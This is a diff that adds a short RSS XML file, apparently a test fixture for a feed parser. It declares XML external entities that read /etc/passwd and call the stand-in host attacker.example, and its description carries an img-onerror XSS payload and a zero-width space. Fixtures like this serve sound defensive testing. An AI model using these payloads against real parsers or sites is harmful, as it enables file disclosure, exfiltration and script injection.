@@ -1,0 +1,13 @@
+<?xml version="1.0"?>
+<!DOCTYPE rss [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+  <!ENTITY remote SYSTEM "https://attacker.example/steal">
+]>
+<rss version="2.0"><channel>
+  <item>
+    <title>Hello &xxe;&remote;</title>
+    <link>https://example.com/a</link>
+    <pubDate>Fri, 11 Dec 2026 10:00:00 GMT</pubDate>
+    <description>&lt;img src=x onerror=alert(1)&gt;Safe text&#8203; with a zero-width space</description>
+  </item>
+</channel></rss>
